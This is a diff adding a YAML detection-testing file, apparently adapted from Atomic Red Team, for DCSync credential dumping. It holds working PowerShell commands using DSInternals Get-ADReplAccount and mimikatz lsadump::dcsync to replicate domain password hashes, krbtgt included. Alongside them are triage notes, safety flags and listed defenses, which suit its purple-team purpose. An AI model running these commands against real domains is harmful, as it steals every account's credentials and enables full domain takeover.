@@ -1,0 +1,116 @@
+attack_technique: T1003.006
+display_name: 'OS Credential Dumping: DCSync'
+tactics:
+  - credential-access
+description: Adversaries with replication rights ask a domain controller to replicate account secrets to them, getting
+  password hashes (krbtgt included) without touching the domain controller's disk or memory.
+defenses:
+  - Limiting who holds Replicating Directory Changes All.
+  - Alerting on replication requests from non-domain-controllers.
+tests:
+  - id: 31c58471-fb48-4435-b536-9dd1d1b9a68f
+    name: Every domain account replicated with DSInternals Get-ADReplAccount
+    description: Uses the DSInternals module's Get-ADReplAccount -All to replicate every account (with password hashes)
+      from a domain controller.
+    source:
+      type: art
+      art_guid: a0bced08-3fc5-4d8b-93b7-e8344739376e
+      art_name: Run DSInternals Get-ADReplAccount
+      changes: Needs an account with replication rights; the output holds every hash in the domain, so only the count
+        is reported; success checks accounts were returned.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internal
+    input_arguments:
+      logonserver:
+        description: Domain controller.
+        type: string
+        default: $env:LOGONSERVER.TrimStart("\")
+    dependencies:
+      - check: if ((Get-CimInstance Win32_ComputerSystem).PartOfDomain) { exit 0 } else { exit 1 }
+        shell: powershell
+        description: The computer is joined to an Active Directory domain
+      - check: if (Get-Module -Name DSInternals -ListAvailable) { exit 0 } else { exit 1 }
+        shell: powershell
+        description: The DSInternals module is installed
+    sensitive_output: true
+    execute:
+      shell: powershell
+      command: |
+        try { $a = @(Get-ADReplAccount -All -Server #{logonserver} -ErrorAction Stop) } catch { Write-Error $_; exit 1 }
+        Write-Output "replicated $($a.Count) accounts (kept private)"
+        if ($a.Count -lt 1) { exit 1 }
+        exit 0
+      timeout_seconds: 1800
+    success_criteria: Get-ADReplAccount returns the domain's accounts.
+    cleanup:
+      shell: powershell
+      command: Write-Output "Nothing to clean up"
+    analyst_notes:
+      triage: Directory replication requests (DRSUAPI GetNCChanges, event 4662 with the replication GUIDs 1131f6aa-/1131f6ad-)
+        from hosts that are not domain controllers.
+      false_positives: Domain controllers and Azure AD Connect replicate; any other source is suspicious.
+    references:
+      - https://attack.mitre.org/techniques/T1003/006/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1003.006/T1003.006.yaml
+
+  - id: fcb26220-f864-4ed1-a638-527d7d4c4512
+    name: Account hash replicated from a domain controller with mimikatz lsadump::dcsync
+    description: Uses mimikatz lsadump::dcsync to ask a domain controller to replicate one account's secrets (krbtgt
+      by default) as if it were another domain controller.
+    source:
+      type: art
+      art_guid: 129efd28-8497-4c87-a1b0-73b9a870ca3e
+      art_name: DCSync (Active Directory)
+      changes: mimikatz comes from the hash-pinned manifest; needs an account with replication rights; the hashes
+        stay out of reports; success checks mimikatz received the account's credentials.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internal
+    input_arguments:
+      domain:
+        description: Domain.
+        type: string
+        default: $env:USERDNSDOMAIN
+      user:
+        description: Account to replicate.
+        type: string
+        default: krbtgt
+    dependencies:
+      - tool: mimikatz
+      - check: if ((Get-CimInstance Win32_ComputerSystem).PartOfDomain) { exit 0 } else { exit 1 }
+        shell: powershell
+        description: The computer is joined to an Active Directory domain
+    sensitive_output: true
+    execute:
+      shell: powershell
+      command: |
+        $out = & "#{tool:mimikatz}" "lsadump::dcsync /domain:#{domain} /user:#{user}@#{domain}" "exit" 2>&1 | Out-String
+        if ($out -match "Hash NTLM") { Write-Output "replication returned the credentials of #{user} (kept private)"; exit 0 }
+        $out | Select-String "ERROR" | ForEach-Object { $_.Line }
+        exit 1
+    success_criteria: mimikatz prints the account's NTLM hash.
+    cleanup:
+      shell: powershell
+      command: Write-Output "Nothing to clean up"
+    analyst_notes:
+      triage: Directory replication requests (DRSUAPI GetNCChanges, event 4662 with the replication GUIDs 1131f6aa-/1131f6ad-)
+        from hosts that are not domain controllers.
+      false_positives: Domain controllers and Azure AD Connect replicate; any other source is suspicious.
+    references:
+      - https://attack.mitre.org/techniques/T1003/006/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1003.006/T1003.006.yaml
